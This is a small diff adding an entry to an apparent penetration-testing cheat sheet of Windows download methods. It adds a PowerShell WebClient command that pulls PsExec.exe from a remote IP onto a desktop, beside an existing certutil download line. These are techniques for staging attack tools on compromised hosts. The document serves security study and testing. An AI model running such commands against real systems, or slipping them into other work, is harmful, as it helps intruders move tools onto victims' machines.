@@ -191,6 +191,11 @@ OR
 
 OR
 
+###### Powershell Download     
+`IEX (new-object System.Net.WebClient).DownloadFile('http://10.10.10.10/PsExec.exe','C:\Users\hostname\Desktop\PsExec.exe')"`    
+
+OR    
+
 ###### Certutil Download    
 `certutil.exe -urlcache -split -f https://myserver/filename outputfilename`
 
